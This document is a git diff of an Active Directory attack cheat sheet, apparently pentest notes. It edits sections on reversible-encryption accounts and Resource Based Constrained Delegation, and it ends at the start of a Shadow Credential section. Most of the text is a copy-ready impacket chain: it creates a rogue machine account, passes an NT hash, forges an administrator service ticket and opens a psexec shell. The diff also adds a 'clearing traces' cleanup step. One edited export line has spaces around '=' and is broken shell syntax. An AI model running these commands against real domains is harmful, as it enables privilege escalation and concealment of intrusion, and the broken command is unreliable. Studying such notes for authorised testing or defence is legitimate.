@@ -126,6 +126,7 @@ Powerview.ps1 to check for Reversible Encryption Option
 Get-DomainUser -Identity * | ? {$_.useraccountcontrol -like '*ENCRYPTED_TEXT_PWD_ALLOWED*'} |select samaccountname,useraccountcontro
 ```
 ### Resource Based Constrained Delegation Attack
+>Only need a normal domain user plus GenericWrite/GenericAll/WriteDACL over object
 ```
 Detection:
 Get-DomainComputer | Get-ObjectAcl -ResolveGUIDs | Foreach-Object {$_ | Add-Member -NotePropertyName Identity -NotePropertyValue (ConvertFrom-SID $_.SecurityIdentifier.value) -Force; $_} | Where-Object { $_.ActiveDirectoryRights -like '*GenericWrite*' }
@@ -155,17 +156,14 @@ Bloodhound showing GenericAll privileges on the Domain Controller
 impacket-addcomputer -computer-name 'evilpc$' -computer-pass 'h4x' corp.com/mary -hashes :942f15864b02fdee9f742616ea1eb778
 impacket-rbcd -action write -delegate-to "target$" -delegate-from "evilpc$" corp.com/mary -hashes :942f15864b02fdee9f742616ea1eb778
 impacket-getST -spn cifs/target.corp.com -impersonate administrator 'corp.com/evilpc$:h4x' -dc-ip dc_ip
-export KRB5CCNAME=./Administrator@cifs_resourcedc.resourced.local@RESOURCED.LOCAL.ccache
+export KRB5CCNAME = path_to_Administrator@cifs_resourcedc.resourced.local@RESOURCED.LOCAL.ccache
 impacket-psexec administrator@target.corp.com -k -no-pass
 ```
+For clearing traces:
+```
+rbcd.py -action remove 
+```
 ![image](https://github.com/user-attachments/assets/dbf59a75-11c3-4517-b0e7-60f5894aba5b)
-```
-export KRB5CCNAME=./Administrator@cifs_resourcedc.resourced.local@RESOURCED.LOCAL.ccache
-
-Change resourcedc.resourced.local machin_ip_address in /etc/hosts
-
-impacket-psexec -k -no-pass resourcedc.resourced.local -dc-ip 192.168.x.x
-```
 ### Shadow Credential Attack
 Prerequsites:  
 1. have write permission on msDS-KeyCredentialLink property over targeted account
